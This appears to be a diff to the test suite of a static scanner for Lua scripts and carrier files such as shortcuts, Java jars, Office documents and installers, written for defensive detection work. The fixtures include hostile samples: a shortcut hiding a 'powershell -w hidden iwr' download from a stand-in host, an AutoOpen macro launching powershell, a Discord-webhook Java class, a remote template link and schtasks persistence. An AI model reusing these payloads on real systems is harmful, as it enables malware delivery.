@@ -5,6 +5,7 @@ import io
 import lzma
 import os
 import random
+import struct
 import sys
 import tempfile
 import time
@@ -13,7 +14,7 @@ import zipfile
 import zlib
 from unittest import mock
 
-from lua_static_check import bytecode, cli, files, luatext, pe, prometheus, python, report, scan, scramble, unpack
+from lua_static_check import bytecode, carriers, cli, files, luatext, pe, prometheus, python, report, scan, scramble, unpack
 from tests import samples
 
 TEXTS = ["string", "print", "table.insert", "https://example.com/a", "os.execute", "x"]
@@ -72,6 +73,20 @@ class Unpackers(unittest.TestCase):
         self.assertEqual(result.texts[:len(texts)], texts)
         self.assertTrue(result.mostly)
         self.assertFalse(result.complete)
+
+    def test_whole_list_of_luraph14(self):
+        texts = samples.SCRIPT + [f"menu entry number {i}" for i in range(20)] + ["x", "ui"]
+        result = self.one(samples.luraph14(texts, listed=88000, data_items=[b"\xee\x91\x02"]), "Luraph 14")
+        self.assertEqual(result.texts, list(dict.fromkeys(texts)))
+        self.assertTrue(result.complete)
+        self.assertIn("1 of them are data", result.notes[1])
+        # long data could hide something, so this is not called complete
+        noise = random.Random(1)
+        hidden = bytes(noise.randrange(256) for _ in range(50))
+        self.assertFalse(self.one(samples.luraph14(texts, listed=88000, data_items=[hidden]), "Luraph 14").complete)
+        # without the right size there is no proof
+        source = samples.luraph14(texts, listed=88000).replace(b"(88000)", b"(87000)")
+        self.assertFalse(self.one(source, "Luraph 14").complete)
 
     def test_unknown_luraph_version_is_not_passed_over(self):
         source = b'--[[ Luraph Obfuscator v99.1 ]] return f("LPH?' + b"zyxw~!" * 60 + b'")'
@@ -672,6 +687,140 @@ class Prometheus(unittest.TestCase):
         self.assertLess(time.monotonic() - start, 20)
 
 
+class Carriers(unittest.TestCase):
+    """Shortcuts, Java, Office files and installers."""
+
+    def walk(self, name, data):
+        with tempfile.TemporaryDirectory() as folder:
+            path = os.path.join(folder, name)
+            with open(path, "wb") as handle:
+                handle.write(data)
+            return list(files.walk(path))
+
+    def verdicts(self, name, data):
+        return {e.name: report.describe(e.name, e.data)[0] for e in self.walk(name, data) if not e.problem}
+
+    @staticmethod
+    def zipped(*items):
+        out = io.BytesIO()
+        with zipfile.ZipFile(out, "w") as archive:
+            for name, data in items:
+                archive.writestr(name, data)
+        return out.getvalue()
+
+    def test_shortcut(self):
+        data = samples.shortcut("C:\\Windows\\System32\\cmd.exe", " " * 300 + "/c powershell -w hidden iwr http://x.test/a")
+        text = "\n".join(report.describe("readme.txt.lnk", data)[2])
+        self.assertIn("cmd.exe /c powershell -w hidden iwr", text)
+        self.assertIn("hides a command", text)
+        self.assertIn("longer than Windows shows", text)
+        self.assertNotIn("Reason to look", "\n".join(report.describe("a.lnk", samples.shortcut("C:\\game.exe", "-x"))[2]))
+        self.assertIn("damaged", "\n".join(report.describe("a.lnk", data[:90])[2]))
+
+    def test_java(self):
+        bad = samples.java_class(["https://discord.com/api/webhooks/1/x"], [("java/lang/Runtime", "exec")])
+        good = samples.java_class(["hello", "localStorage"], [("java/lang/String", "length")])
+        self.assertEqual(carriers.java_class(bad)[1], ["java/lang/Runtime.exec"])
+        self.assertEqual(self.verdicts("mod.jar", self.zipped(("a/A.class", good), ("a/B.class", bad)))
+                         ["mod.jar" + files.JAVA], report.READ)
+        self.assertEqual(self.verdicts("mod.jar", self.zipped(("a/A.class", good)))["mod.jar" + files.JAVA], report.FINE)
+        self.assertEqual(self.verdicts("A.class", bad)["A.class" + files.JAVA], report.READ)
+        broken = [e.problem for e in self.walk("mod.jar", self.zipped(("a/A.class", bad[:60]))) if e.problem]
+        self.assertIn("1 of 1 Java classes", broken[0])
+
+    def test_macro_packing(self):
+        # the worked example of Microsoft's own description of the format
+        packed = bytes.fromhex("012fb00023616161626364658266007061676869 6a0138 0861 6b6c0030 6d6e6f70 0671 0270 0410"
+                               "7273747576 1077 78797a00 3c".replace(" ", ""))
+        self.assertEqual(carriers.vba(packed), b"#aaabcdefaaaaghijaaaaaklaaamnopqaaaaaaaaaaaarstuvwxyzaaa")
+
+    def test_office_macros(self):
+        source = b'e VB_Name = "M"\r\nSub AutoOpen()\r\nCreateObject("WScript.Shell").Run "powershell"\r\nEnd Sub\r\n'
+        old = samples.ole([("Module1", samples.macro(source)), ("_VBA_PROJECT", b"x"), ("WordDocument", bytes(5000))])
+        self.assertEqual(files.kind(old), "OFFICE FILE")
+        for name, data in (("a.doc", old), ("a.docm", self.zipped(("word/vbaProject.bin", old)))):
+            found = self.verdicts(name, data)
+            self.assertEqual([v for n, v in found.items() if n.endswith(".vba")], [report.READ])
+        self.assertEqual(self.verdicts("b.doc", samples.ole([("WordDocument", bytes(5000))])), {"b.doc": report.FINE})
+        for streams, word in (([("_VBA_PROJECT", b"x")], "macros"), ([("EncryptedPackage", b"x")], "password"),
+                              ([("Workbook", struct.pack("<HH", 0x85, 8) + bytes(5) + b"\1\0\0")], "Excel 4")):
+            self.assertTrue(any(word in (e.problem or "") for e in self.walk("c.xls", samples.ole(streams))), word)
+
+    def test_file_in_document(self):
+        content = b"os.execute('x')"
+        part = bytes(6) + b"a.lua\0C:\\a.lua\0" + bytes(4) + struct.pack("<I", 2) + b"t\0" + struct.pack("<I", len(content)) + content
+        found = self.verdicts("a.doc", samples.ole([("\1Ole10Native", part)]))
+        self.assertEqual(found["a.doc >> a.lua"], report.READ)
+
+    def test_document_that_loads_a_template(self):
+        link = '<Relationship Id="1" Type="http://x.test/%s" Target="http://x.test/a.dotm" TargetMode="External"/>'
+        for sort, result in (("attachedTemplate", report.READ), ("hyperlink", report.FINE)):
+            found = self.verdicts("a.docx", self.zipped(("word/_rels/settings.xml.rels", link % sort)))
+            self.assertEqual(found["a.docx >> word/_rels/settings.xml.rels"], result)
+
+    def test_msi(self):
+        data = samples.msi([(50, "cmd.exe", "/c start x"), (38, "", 'CreateObject("WScript.Shell").Run "powershell"'),
+                            (6, "run", "")], [("Binary.run", b"os.execute()"), ("Binary.lib", samples.dll({"a.dll": ["x"]}))])
+        self.assertEqual(files.kind(data), "MSI INSTALLER")
+        found = self.verdicts("a.msi", data)
+        self.assertEqual(found["a.msi >> step 2.vbs"], report.READ)
+        self.assertIn("a.msi >> Binary.run.vbs", found)
+        self.assertEqual(found["a.msi >> Binary.lib"], report.PROGRAM)
+        self.assertIn("cmd.exe /c start x", "\n".join(report.describe("a.msi", data)[2]))
+
+    def test_nsis(self):
+        inner = [("one.lua", b"os.execute('x')"), ("two.lua", b"print(1)"), ("lib.dll", samples.dll({"a.dll": ["x"]}))]
+        for solid in (True, False):
+            data = samples.nsis(inner, ["schtasks /create /tn x"], solid)
+            found = self.verdicts("setup.exe", data)
+            self.assertEqual(found, {"setup.exe": report.PROGRAM, "setup.exe >> one.lua": report.READ,
+                                     "setup.exe >> two.lua": report.FINE, "setup.exe >> lib.dll": report.PROGRAM})
+            self.assertIn("schtasks", "\n".join(report.describe("setup.exe", data)[2]))
+            broken = self.walk("setup.exe", data[:data.index(b"NullsoftInst") + 40])
+            self.assertTrue(any("NOT CHECKED" in (e.problem or "") for e in broken))
+
+    def test_cab(self):
+        inner = [("a.lua", b"os.execute('x')" * 4000), ("b.lua", b"print(1)")]
+        data = samples.cab(inner)
+        self.assertEqual(carriers.cab(data, 10**6), inner)
+        self.assertEqual(self.verdicts("a.cab", data)["a.cab >> a.lua"], report.READ)
+        # in the middle of a program
+        self.assertIn("a.exe >> archive in it >> a.lua", self.verdicts("a.exe", samples.dll({"a.dll": ["x"]}, data)))
+
+    def test_what_cannot_be_opened_is_said(self):
+        program = samples.dll({"a.dll": ["x"]})
+        for extra, word in ((b"Inno Setup Setup Data (6.2.2)", "Inno Setup 6.2.2"), (b"AU3!EA06", "AutoIt")):
+            self.assertTrue(any(word in (e.problem or "") for e in self.walk("a.exe", program + extra)), word)
+
+    def test_protection(self):
+        plain = samples.dll({"a.dll": ["x"]})
+        self.assertEqual(pe.PE(plain).protection(), [])
+        for section, name in ((b".vmp0\0\0\0", "VMProtect"), (b".themida", "Themida"), (b"UPX0\0\0\0\0", "UPX")):
+            data = plain.replace(b".rdata\0\0", section)
+            self.assertIn(name, pe.PE(data).protection()[0])
+            self.assertIn(name, "\n".join(report.describe("a.dll", data)[2]))
+
+    def test_names_of_protectors(self):
+        packed = b"return(function(...)local a='" + b"\\065" * 900 + b"' end)(...)"
+        for start, name in ((b"--[[ v1.0.0 https://wearedevs.net/obfuscator ]] ", "WeAreDevs"), (b"-- AztupBrew V2 ", "AztupBrew"),
+                            (b"--[[ Obfuscated with SomethingNew 3.1 ]]", "SomethingNew 3.1")):
+            result = scan.scan(start + b"\n" + packed)
+            self.assertIn(name, [r.protector for r in result.protectors])
+            self.assertTrue(result.blind)
+        self.assertFalse(scan.scan(b"-- works with moonsec and luraph\nprint(1)\n").blind)
+
+    def test_damage_never_crashes(self):
+        random.seed(4)
+        good = [samples.shortcut("C:\\a.exe", "x"), samples.java_class(["a"], [("b", "c")]), samples.nsis([("a.lua", b"x")], ["b"]),
+                samples.msi([(50, "a", "b")]), samples.ole([("M", samples.macro(b"e x"))]), samples.cab([("a", b"b" * 99)])]
+        for source in good:
+            for _ in range(60):
+                broken = bytearray(source)
+                for _ in range(4):
+                    broken[random.randrange(len(broken))] = random.randrange(256)
+                self.verdicts("x.bin", bytes(broken[:random.randrange(20, len(broken) + 1)]))
+
+
 class CommandLine(unittest.TestCase):
     def run_cli(self, *args):
         out, err = io.StringIO(), io.StringIO()
@@ -696,6 +845,19 @@ class CommandLine(unittest.TestCase):
         code, out, _ = self.run_cli("list", self.folder)
         self.assertEqual(code, 0)
         self.assertRegex(out, r"WINDOWS PROGRAM\s+fake\.lua\s+<-- look at this")
+
+    def test_dropped_files(self):
+        answers = iter(["r", ""])
+        out, target = io.StringIO(), os.path.join(self.folder, "reports")
+        paths = [os.path.join(self.folder, "bad.lua"), os.path.join(self.folder, "good.lua")]
+        with contextlib.redirect_stdout(out):
+            code = cli.dropped(paths, target, lambda text: next(answers))
+        self.assertEqual(code, 1)
+        self.assertIn("READ IT FIRST: bad.lua", out.getvalue())
+        self.assertEqual(sorted(os.listdir(target)), ["bad.lua-1.md", "good.lua-1.md"])
+        answers = iter([f'"{paths[1]}"', ""])  # started without a file: a path can be pasted
+        with contextlib.redirect_stdout(out):
+            self.assertEqual(cli.dropped([], target, lambda text: next(answers)), 0)
 
     def test_scan(self):
         code, out, _ = self.run_cli("scan", self.folder)
